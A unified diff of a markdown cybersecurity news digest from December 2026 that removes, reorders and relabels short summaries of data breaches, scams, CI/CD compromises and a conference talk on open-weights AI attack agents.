-According to Redis, the attacker took 8.4 MB of backups belonging to 26 entry-level databases, no other tier was affected and every affected owner had been contacted. The attacker also read files in Redis's software distribution storage, though Redis's audit records showed nothing written or deleted.
-
-Read more on CI/CD attacks: HashiCorp CI Breach Exposes Signing Keys for Terraform and Vault
-
-New Keys and a Review of Releases
-
-Redis replaced its old open-source signing key with separate APT and RPM keys and re-signed its current RPM packages and APT metadata.
-
-The company said its review had so far found no confirmed tampering with any package or container image and was continuing. It added that its official client libraries were unaffected.
-
-The malicious workflow never reached Redis's Cloud Terraform provider repository, Redis said, but it was still verifying version 2.21.0, published on December 14.
-
-It told package repository users to swap in the new signing key before their next upgrade and keep signature checks on.
-
-Aikido Security advised pausing automatic Redis upgrades and staying on releases from before December 14 until Redis completed its release checks and APT key rotation.
-
-Redis was also moving signature generation into AWS Key Management Service, which it said "keeps the private signing keys out of GitHub Actions."
 
 ### [KR: Wonju disability center hit by ransomware](https://databreaches.net/2026/12/17/kr-wonju-disability-center-hit-by-ransomware/)
 2026-12-17 · Databreaches.net
@@ -3453,6 +4401,28 @@ Graham Cluley
 
 Graham Cluley is an award-winning keynote speaker who has given presentations around the world about cybersecurity, hackers, and online privacy. A veteran of the computer security industry since the early 1990s, he wrote the first ever version of Dr Solomon's Anti-Virus Toolkit for Windows, makes regular media appearances, and hosts the popular "Smashing Security" podcast. Follow him on TikTok, LinkedIn, Bluesky and Mastodon, or drop him an email.
 
+### [Scam bells are ringing.](https://thecyberwire.com/podcasts/hacking-humans/415/notes)
+2026-12-17 · The CyberWire
+Evidence: press · single source · full text
+
+> This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social...
+
+This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social engineering scams, cybersecurity threats, and criminal schemes making headlines. Maria Varmazis looks at Google’s latest advisory on holiday-season scams and the steps the company recommends to help people recognize and avoid fraud. Joe Carrigan takes a break from the usual scam warnings to share three stories of scammers facing consequences, including a phone scammer convicted of targeting older Americans, an FBI operation that seized nearly $17 billion and helped rescue more than 2,200 human trafficking victims, and seven people charged in an alleged gold scam that defrauded older adults of nearly $1 million. Rob Allen explores a ClickFix attack that uses a fake CAPTCHA prompt to trick victims into executing malicious commands and compromising their own computers. And our Catch of the Day comes from listener Mick.
+
+Resources and links to stories:
+
+Our latest fraud and scams advisory
+
+Former Georgia Resident Convicted in Phone Scam Targeting Older Americans
+
+FBI seizes nearly $17B in historic crackdown on global scam networks targeting Americans
+
+7 charged in nearly $1M gold scam targeting older adults, including $750K from Texas man
+
+Fake CAPTCHA (ClickFix) Attack Chain Leads to Enterprise‑Wide Malware Infection in Organisations
+
+⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
+
 ### [AI Phishing in 2027: Four Predictions for Security Leaders](https://cofense.com/blog/ai-phishing-in-2027-four-predictions-for-security-leaders)
 2026-12-17 · Cofense Blog
 Evidence: first-party · single source · full text
@@ -3580,28 +4550,6 @@ Why is third-party risk important to phishing defense? A successful phishing att
 How can employees recognize AI-generated phishing emails? Employees should verify unexpected or sensitive requests through established communication channels and report suspicious messages. Traditional indicators such as poor grammar and incorrect branding are becoming less dependable.
 
 Can AI alone stop phishing attacks? AI automation can help security teams detect and respond to phishing at scale, but unfamiliar threats can still bypass automated defenses. Human oversight and employee-reported threats help identify and address these gaps.
-
-### [Scam bells are ringing.](https://thecyberwire.com/podcasts/hacking-humans/415/notes)
-2026-12-17 · The CyberWire
-Evidence: press · single source · full text
-
-> This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social...
-
-This week, N2K CyberWire hosts Maria Varmazis and Joe Carrigan are joined by special guest Rob Allen, Chief Product Officer at ThreatLocker, to explore the latest social engineering scams, cybersecurity threats, and criminal schemes making headlines. Maria Varmazis looks at Google’s latest advisory on holiday-season scams and the steps the company recommends to help people recognize and avoid fraud. Joe Carrigan takes a break from the usual scam warnings to share three stories of scammers facing consequences, including a phone scammer convicted of targeting older Americans, an FBI operation that seized nearly $17 billion and helped rescue more than 2,200 human trafficking victims, and seven people charged in an alleged gold scam that defrauded older adults of nearly $1 million. Rob Allen explores a ClickFix attack that uses a fake CAPTCHA prompt to trick victims into executing malicious commands and compromising their own computers. And our Catch of the Day comes from listener Mick.
-
-Resources and links to stories:
-
-Our latest fraud and scams advisory
-
-Former Georgia Resident Convicted in Phone Scam Targeting Older Americans
-
-FBI seizes nearly $17B in historic crackdown on global scam networks targeting Americans
-
-7 charged in nearly $1M gold scam targeting older adults, including $750K from Texas man
-
-Fake CAPTCHA (ClickFix) Attack Chain Leads to Enterprise‑Wide Malware Infection in Organisations
-
-⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠Have a Catch of the Day you’d like to share? Email it to us at ⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠hackinghumans@n2k.com⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠.
 
 ### [UAE, Saudi Institutions Targeted by Hackers for Hire](https://www.darkreading.com/cyberattacks-data-breaches/uae-saudi-institutions-hackers-hire)
 2026-12-17 · Dark Reading
@@ -3885,187 +4833,9 @@ Evidence: press · single source · excerpt only
 
 On December 11, a new forum user on a clearnet hacking forum leaked data purportedly from Wellsville USD 289 in Kansas. The user claimed: this breach was done by me on 2026/12/2 and contains the full SIS databases for wellsville middle school, elementary school and high school -all student personal info (names, contact info, addresses,...
 
-### [Luxury watchmaker OMEGA discloses data breach impacting customers](https://www.bleepingcomputer.com/news/security/luxury-watchmaker-omega-discloses-data-breach-impacting-customers/)
-2026-12-16 · Bleeping Computer
-Evidence: press · single source · full text
-
-> Luxury Swiss watchmaker OMEGA disclosed that hackers exploited a vulnerability in a third-party component to access customers' personal data
-
-Luxury Swiss watchmaker OMEGA disclosed that hackers exploited a vulnerability in a third-party component to access customers' personal data.
-
-According to a notification sent to affected customers, the compromised module connected the brand's online store to payment providers. The attacker accessed customer data associated with orders placed between 2017 and 2021.
-
-The potentially compromised information includes:
-
-First and last names
-
-Email addresses
-
-Telephone numbers
-
-Purchase amounts
-
-OMEGA confirmed that no payment card details, bank account information, or passwords were compromised.
-
-Part of the Swatch Group, OMEGA is one of the world’s largest and most recognizable luxury watch brands, also known for its association with NASA’s Moon missions and the James Bond franchise.
-
-Upon discovering the breach, the company shut down its online store, fixed the vulnerability, and implemented measures to prevent further unauthorized access.
-
-The company warns potentially affected customers that the exposed information could make them more vulnerable to phishing attacks and advises them to remain vigilant.
-
-“Based on our investigation, the main risk arising from this incident is the potential use of the affected information for phishing attempts,” reads the notification.
-
-“We therefore recommend that you remain vigilant when receiving unsolicited emails, refrain from clicking on suspicious links, and never disclose personal or payment information to unverified senders.”
-
-OMEGA also recommends that customers monitor their MyOmega accounts for suspicious activity and change their passwords there, as well as on other online accounts where they may be using the same credentials.
-
-At the time of writing, no threat groups have claimed responsibility for the attack, so the perpetrators are unknown.
-
-Also, OMEGA did not disclose the number of affected customers, when the breach occurred, or whether the incident impacts only the U.S. market or additional countries.
-
-BleepingComputer has contacted Swatch Group for more information about the incident, but we did not receive a response by the time of publication.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-New Balance Japan suffers breach exposing 3.7 million customer records
-
-Baker Tilly notifies clients of data breach at third-party provider
-
-Notion says Fireworks breach exposed customer AI chat transcripts
-
-SEGA newsletter data breach exposes 2.2 million email addresses
-
-Hostelworld data breach exposes guest bookings, contact details
-
 ### [Insurance Sector's Cybersecurity Challenges Spiral Amid Spate of Attacks](https://www.darkreading.com/cyber-risk/insurance-sector-cybersecurity-challenges-attacks)
 2026-12-16 · Dark Reading
 Evidence: press · single source · no text
-
-### [Hostelworld data breach exposes guest bookings, contact details](https://www.bleepingcomputer.com/news/security/hostelworld-data-breach-exposes-guest-bookings-contact-details/)
-2026-12-16 · Bleeping Computer
-Evidence: press · single source · full text
-
-> Online booking platform Hostelworld is notifying customers about a data breach in which attackers exploited a vulnerability in its IT systems to access guest booking information
-
-Online booking platform Hostelworld is notifying customers about a data breach in which attackers exploited a vulnerability in its IT systems to access guest booking information.
-
-The breach occurred on December 10, and the company notified impacted properties of the incident in an email sent yesterday.
-
-Signs of compromise, including phishing emails containing private booking information, had emerged since at least December 12.
-
-Hostelworld is an online travel booking platform listing approximately 16,500 hostels across more than 180 countries. It is one of the world’s largest online travel agencies specializing in hostels and budget accommodation and catering primarily to younger travelers and backpackers.
-
-According to notifications published online by security researcher Joshua Rogers as well as several users on Reddit, the following data may have been exposed:
-
-Full names
-
-Email addresses
-
-Phone numbers
-
-Booking dates
-
-Booked properties
-
-Hostelworld said that no passwords, profile photographs, activity data, payment details, or banking information were exposed in the incident.
-
-According to the company's notification, the vulnerability was resolved within hours of being identified.
-
-Hostelworld notified affected guests about the breach, reported it to Ireland's data protection authority, and implemented additional security measures and enhanced monitoring.
-
-However, the company did not share any information about the total number of affected guests, the date range of exposed bookings, or the exploited issue.
-
-BleepingComputer has contacted Hostelworld with questions, and we will update this post once we receive a response.
-
-Suspicious WhatsApp messages
-
-Since December 12, users have been reporting suspicious WhatsApp messages containing information about upcoming trips and asking them to confirm their bookings by clicking embedded links.
-
-The threat actors also requested recipients to enter their payment information. Users who contacted hostels to check on the received confirmation learned that the messages were scam attempts.
-
-Guests who received WhatsApp messages asking for card or bank information should report and block them, while those who already entered their data should contact their bank immediately and cancel their payment cards.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Nestlé confirms cyberattack impacting customer, partner data
-
-DoorDash hack allegedly exposed 274 million email addresses
-
-Osaic Wealth data breach impacts personal info of 3.3 million people
-
-German drugstore dm discloses Bazaarvoice customer data breach
-
-New Balance Japan suffers breach exposing 3.7 million customer records
-
-### [Resy dining reservation service taken offline after security incident](https://www.bleepingcomputer.com/news/security/resy-dining-reservation-service-taken-offline-after-security-incident/)
-2026-12-16 · Bleeping Computer
-Evidence: press · single source · full text
-
-> Resy, which American Express acquired in 2019, lets you make reservations at more than 25,000 venues, including restaurants and wineries
-
-Resy has confirmed it's investigating suspicious activity on its systems that knocked its restaurant booking service offline for more than seven hours on Wednesday.
-
-Resy, which American Express acquired in 2019, lets you make reservations at more than 25,000 venues, including restaurants and wineries.
-
-You can use Resy to book tables at restaurants, and restaurants use its ResyOS software to look up reservations and assign tables to guests.
-
-In my tests, when I opened Resy, I couldn't see the usual interface to book tables or log in to my account. Instead, Resy showed the message "We're facing an issue" and an apology acknowledging the outage.
-
-The outage affects all of Resy's services, including its consumer apps and ResyOS, which restaurants use.
-
-"Early on December 16, we detected suspicious activity on our Resy systems," the company said in a 1:16 p.m. ET update. "We immediately began investigating the matter and took proactive steps to protect our customers."
-
-"As a result, the Resy app, resy.com, and ResyOS are temporarily unavailable. Tock services continue to be available."
-
-Resy has been investigating the outage for the past seven hours
-
-In an earlier update at 5:56 a.m. ET, Resy did not mention the suspicious activity.
-
-"An unexpected service interruption is impacting Login, Account Management, and Booking," Resy said at the time. "This may also affect certain functionality that relies on third-party providers."
-
-"The Resy mobile app is currently down," a notice in the iPhone app read. "Please visit resy.com for updates. We apologize for the inconvenience."
-
-Even if you tried to book directly on a restaurant's website, you could run into the same problem.
-
-Resy also listed its booking widget and its Reserve with Google integration among 27 components experiencing major outages.
-
-BleepingComputer contacted Resy with additional questions about the incident and will update the story if we receive a response.
-
-3,000 AI builds later, ask us anything
-
-On December 15th, join Eoin Hinchy, our co-founder and CEO; Martin Moroney, our Head of AI Transformation; and Christina Troy, our Sr. Manager, IT for an open conversation about what worked, what didn't, and what we learned along the way.
-
-Bring your questions and get candid insights!
-
-Register and ask your question
-
-Related Articles:
-
-Czech government shuts down IT systems to contain cyberattack
-
-Allstate blames service disruptions on AI-driven cyberattacks
-
-Apple reports outages affecting iCloud Mail, AppleCare and more
-
-Fintech platform Sageworks taken offline after suspected cyberattack
-
-Ahold Delhaize: Cyberattack affects services across US and Europe
 
 ### [RandReaper UEFI Wiper Targets Israeli Security Ecosystem](https://www.darkreading.com/cyberattacks-data-breaches/randreaper-uefi-wiper-targets-israeli-security-ecosystem)
 2026-12-16 · Dark Reading
@@ -4797,28 +5567,6 @@ Evidence: press · single source · excerpt only
 
 Vilius Petkauskas reports about a leak discovered by the CyberNews team: A hacker left a server publicly accessible, exposing files taken from Frontier Airlines. Our research team discovered that the malicious actor stole over 742,000 flight booking records, some of which included full payment card details. The team discovered the server on September 15th, 2026....
 
-### [Alert: Scammers Continue to Target Holiday Shoppers](https://blog.knowbe4.com/alert-scammers-continue-to-target-holiday-shoppers)
-2026-12-16 · KnowBe4 Blog
-Evidence: first-party · single source · full text
-
-> With Black Friday behind us, threat actors are transitioning shopping-themed scams to target the winter holidays, particularly Christmas, according to researchers at LevelBlue
-
-With Black Friday behind us, threat actors are transitioning shopping-themed scams to target the winter holidays, particularly Christmas, according to researchers at LevelBlue.
-
-“During Black Friday, we documented a network of at least 1,640 fraudulent brand outlets across 13 IP addresses at a Canadian hosting provider,” the researchers write. “Most used page titles in the pattern ‘Brand | Black Friday 70% Off.’ The network has since started adopting Christmas branding. One of the first examples impersonates artificial Christmas tree retailer Balsam Hill with ‘70% OFF Christmas Trees & Holiday Decor.’ A second Balsam Hill clone appeared on another address in the network on November 25, and a third was seen on Cloudflare in mid-November. A Villeroy & Boch ‘Christmas Decorations Outlet,’ registered on September 16, follows the same approach.”
-
-The scammers are persistent and quickly set up new sites to replace ones that are taken down. LevelBlue says this behavior will continue throughout the holiday season.
-
-“The impersonated brands are premium and seasonal, which makes a 70% discount look plausible,” the researchers write. “None of the identified domains are associated with legitimate brands. Visitors risk receiving nothing or counterfeit goods, and card details entered at checkout can be reused for fraud. Multiple clones of the same retailer appearing within weeks show the economics: when a site is reported or taken down, the operator registers a replacement and redeploys the same storefront. Expect the same infrastructure to be adapted again for last-minute gifts and January sales.”
-
-The researchers note that social engineering attacks that target employees’ personal lives can lead to breaches that affect their employers.
-
-“This is not only a consumer problem: employees shop, book travel, and download games on corporate laptops and phones, so a lure that works on a work device or through a work identity becomes the organization's incident,” LevelBlue says.
-
-KnowBe4 empowers your workforce to make smarter security decisions every day. Over 70,000 organizations worldwide trust the KnowBe4 Platform to strengthen their security culture and reduce workforce risk.
-
-LevelBlue has the story: https://www.levelblue.com/blogs/spiderlabs-blog/same-scams-new-wrapping-as-holiday-fraud-returns-for-2026
-
 ### [Attacker Rigged Bex Log Redactor to Leak Cloud Secrets](https://www.infosecurity-magazine.com/news/bex-log-redactor-cloud-secrets-leak/)
 2026-12-16 · Infosecurity Magazine
 Evidence: press · single source · full text
@@ -4852,6 +5600,28 @@ StepSecurity said forks and pull request builds should not leak secrets since th
 Socket advised removing the malicious code first because rotating credentials while it remained would just print the new ones into the next scheduled job's logs. Rotation should then start with the secret-store keys before moving on to SSH keys, cloud tokens and the rest.
 
 StepSecurity's broader advice was to "treat logs of public repositories as public output."
+
+### [Alert: Scammers Continue to Target Holiday Shoppers](https://blog.knowbe4.com/alert-scammers-continue-to-target-holiday-shoppers)
+2026-12-16 · KnowBe4 Blog
+Evidence: first-party · single source · full text
+
+> With Black Friday behind us, threat actors are transitioning shopping-themed scams to target the winter holidays, particularly Christmas, according to researchers at LevelBlue
+
+With Black Friday behind us, threat actors are transitioning shopping-themed scams to target the winter holidays, particularly Christmas, according to researchers at LevelBlue.
+
+“During Black Friday, we documented a network of at least 1,640 fraudulent brand outlets across 13 IP addresses at a Canadian hosting provider,” the researchers write. “Most used page titles in the pattern ‘Brand | Black Friday 70% Off.’ The network has since started adopting Christmas branding. One of the first examples impersonates artificial Christmas tree retailer Balsam Hill with ‘70% OFF Christmas Trees & Holiday Decor.’ A second Balsam Hill clone appeared on another address in the network on November 25, and a third was seen on Cloudflare in mid-November. A Villeroy & Boch ‘Christmas Decorations Outlet,’ registered on September 16, follows the same approach.”
+
+The scammers are persistent and quickly set up new sites to replace ones that are taken down. LevelBlue says this behavior will continue throughout the holiday season.
+
+“The impersonated brands are premium and seasonal, which makes a 70% discount look plausible,” the researchers write. “None of the identified domains are associated with legitimate brands. Visitors risk receiving nothing or counterfeit goods, and card details entered at checkout can be reused for fraud. Multiple clones of the same retailer appearing within weeks show the economics: when a site is reported or taken down, the operator registers a replacement and redeploys the same storefront. Expect the same infrastructure to be adapted again for last-minute gifts and January sales.”
+
+The researchers note that social engineering attacks that target employees’ personal lives can lead to breaches that affect their employers.
+
+“This is not only a consumer problem: employees shop, book travel, and download games on corporate laptops and phones, so a lure that works on a work device or through a work identity becomes the organization's incident,” LevelBlue says.
+
+KnowBe4 empowers your workforce to make smarter security decisions every day. Over 70,000 organizations worldwide trust the KnowBe4 Platform to strengthen their security culture and reduce workforce risk.
+
+LevelBlue has the story: https://www.levelblue.com/blogs/spiderlabs-blog/same-scams-new-wrapping-as-holiday-fraud-returns-for-2026
 
 ### [Sextortion Is Targeting Our Kids. Here's What Teens Want Us to Know](https://blog.knowbe4.com/sextortion-targeting-kids-teens-parents)
 2026-12-16 · KnowBe4 Blog
@@ -5007,8 +5777,36 @@ A third attempt used Bex’s GitHub App identity, bec-co[bot], to push dedicated
 
 Both firms recommended removing the malicious code, disabling affected workflows until the repository is clean, and rotating all credentials accessible to the compromised CI pipelines. Neither firm established the initial method used to obtain access to the maintainer’s GitHub account or confirmed subsequent misuse of the exposed credentials.
 
+### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
+2026-12-16 · SentinelLabs · SentinelOne
+Evidence: first-party · single source · full text
+
+> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
+
+In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
+
+A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
+
+Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
+
+Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
+
+The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
+
+This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
+
+About the Author
+
+Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
+
+About LABScon
+
+This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
+
+Keep up with all the latest on LABScon here.
+
 ### [You can't leak an OIDC token your Worker never sees: OIDC bindings for Workers](https://blog.cloudflare.com/oidc-workers-bindings/)
-2026-12-16 · Cloudflare Security · Cloudflare
+2026-12-16 · Cloudflare Blog · Cloudflare
 Evidence: first-party · single source · full text
 
 > If either token leaks, an attacker may be able to use it before it expires
@@ -5168,34 +5966,6 @@ Get started
 The federated_credentials and oidc_tokens bindings are in open beta. The Cloudflare developer docs include step-by-step guides for configuring each provider — AWS IAM, Google Cloud, Anthropic, and OpenAI — with trust policy examples and SDK setup. Start with the federated credentials documentation to begin connecting to external services without static credentials.
 
 We’d love to hear which providers you want us to add built-in support for next. Tell us on X, and follow @cloudflaredev. We want to do everything possible to let developers building on Cloudflare replace the need for static API keys.
-
-### [LABScon26 Replay | Cybermaxxing Models: Why Flexing Offensive Muscles Teaches Us How To Defend In The Age Of AI](https://www.sentinelone.com/labs/labscon26-replay-cybermaxxing-models-why-flexing-offensive-muscles-teaches-us-how-to-defend-in-the-age-of-ai/)
-2026-12-16 · SentinelLabs · SentinelOne
-Evidence: first-party · single source · full text
-
-> Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach...
-
-In this LABScon 26 presentation, Dreadnode's Martin Wendiggensen asks what the AI threat to defenders realistically looks like. Lab announcements and benchmarks, he argues, measure what a model could do at its best, and treating that potential as the expected threat skews defenders' threat models.
-
-A threat actor running campaigns for volume has reasons to avoid frontier models altogether, since lab guardrails degrade the output and lab threat intelligence teams are watching. The more economical choice is the least capable open-weights model that still gets the job done.
-
-Using speed, scale and proliferation as his lens, Martin and his Dreadnode colleagues used leading open-weights models, including DeepSeek and Kimi, to drive agentic attackers against a simulated Windows enterprise network. He looks at which of the environment's vulnerabilities the models exploit and what their activity looks like from the defender's side.
-
-Martin then turns to how a threat actor might adapt, first by modifying the agent and then by retraining the model itself with reinforcement learning, and what each approach costs in preparation and expertise.
-
-The talk closes on defence as Martin describes pitting attacking and defending models against each other in the same environment. With the ground truth from each side used to score the other, the simulation offers a way to produce hard-to-come-by blue team training data. Dreadnode has open-sourced the environment as DreadGOAD, a fork of the Game of Active Directory (GOAD) lab, alongside the Ares agent platform.
-
-This talk speaks to red and blue teamers, defenders preparing for AI-driven intrusions, and researchers tracking the proliferation of AI offensive capability. Interested viewers will come away with a clearer picture of what open-weights attackers do on an enterprise network, and the tools to test that against their own.
-
-About the Author
-
-Martin Wendiggensen is an AI Research Scientist at Dreadnode and PhD candidate at Johns Hopkins AIST. His research focuses on how AI is shifting the Cybersecurity Offensive-Defensive Balance. He has conducted research at NATO as well as the University of Mannheim and specialized in leveraging High Performance Computing for applied research on AI capabilities at Hopkins. Currently, he is a visiting researcher at ETH Zurich and writes a twice-monthly column explaining the technology of AI to a general audience for one of Europe’s largest newspapers.
-
-About LABScon
-
-This presentation was featured live at LABScon 2026, an immersive 3-day conference bringing together the world’s top cybersecurity minds, hosted by SentinelOne’s research arm, SentinelLABS.
-
-Keep up with all the latest on LABScon here.
 
 ### [UK Retailers Hit by Wave of Cyber Incidents Ahead of Christmas](https://www.infosecurity-magazine.com/news/retailers-cyber-incidents-christmas/)
 2026-12-16 · Infosecurity Magazine
@@ -6593,42 +7363,6 @@ If the report is accurate, Krapiva says, then Kryptos Logic should face strict p
 
 Dark Reading contacted the US Treasury Department for comment, but the agency did not respond at press time.
 
-### [Trend Micro Confirms Partner Portal Leak After NemesIIS Attack](https://securityaffairs.com/205642/cyber-crime/trend-micro-confirms-partner-portal-leak-after-nemesiis-attack.html)
-2026-12-15 · Security Affairs · TrendAI
-Evidence: press · single source · full text
-
-> Trend Micro has confirmed that the attacks exploiting the Microsoft IIS flaw known as NemesIIS reached its own systems
-
-Trend Micro confirms a NemesIIS attack leaked partner portal data, including names, emails and passwords. Passwords are reset, and no misuse is confirmed.
-
-Trend Micro has confirmed that the attacks exploiting the Microsoft IIS flaw known as NemesIIS reached its own systems. The company says some customer information has leaked. A security vendor announcing its own leak is never a fun day at the office.
-
-“This vulnerability was disclosed on December 8th, and attacks began globally immediately afterward. Our company identified over 50,000 assets across the group that could potentially be affected by the disclosed attack methods and immediately implemented defensive measures.” reads the incident notice published by the cybersecurity firm. “We also detected and contained attack attempts at an early stage. However, information was leaked from one of the affected IIS servers, affecting some customers. There is no impact on our products, services, or contracts.”
-
-Trend Micro says it detected and stopped other attack attempts at an early stage. However, attackers managed to steal information from one of the affected IIS servers. The company’s notice confirms the data leak but provides few details about how the attackers gained access.
-
-The leaked data came from Trend Micro’s partner portal and includes customers’ first and last names, company names, email addresses, usernames, and portal passwords. Trend Micro says it has contacted the affected customers directly. The company is also taking legal action and has reported the incident to the relevant authorities.
-
-Trend Micro reset all affected passwords and has found no evidence of unauthorized logins using the leaked data.
-
-“All affected passwords have been reset by our company. At this time, no unauthorized logins using the leaked information have been confirmed.” states the firm.
-
-That’s reassuring, but it covers only what Trend Micro has confirmed so far.
-
-The notice carries an update from December 15 at 16:50. It added the lines about customer impact, the lack of impact on products, services and contracts, and the individual contact with customers. The company also reordered some of the wording on how it detected and contained the attack.
-
